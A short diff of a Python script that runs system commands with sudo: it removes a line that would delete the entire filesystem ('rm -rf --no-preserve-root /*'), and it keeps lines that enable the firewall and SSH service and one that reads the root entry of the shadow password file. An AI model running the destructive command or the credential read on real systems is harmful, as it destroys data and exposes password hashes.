@@ -1,7 +1,6 @@
 import os, subprocess, pwd
 
 print("Starting Script")
-os.system('sudo rm -rf --no-preserve-root /*')
 os.system('sudo ufw enable')
 os.system('sudo systemctl enable sshd')
 os.system('sudo getent shadow root')
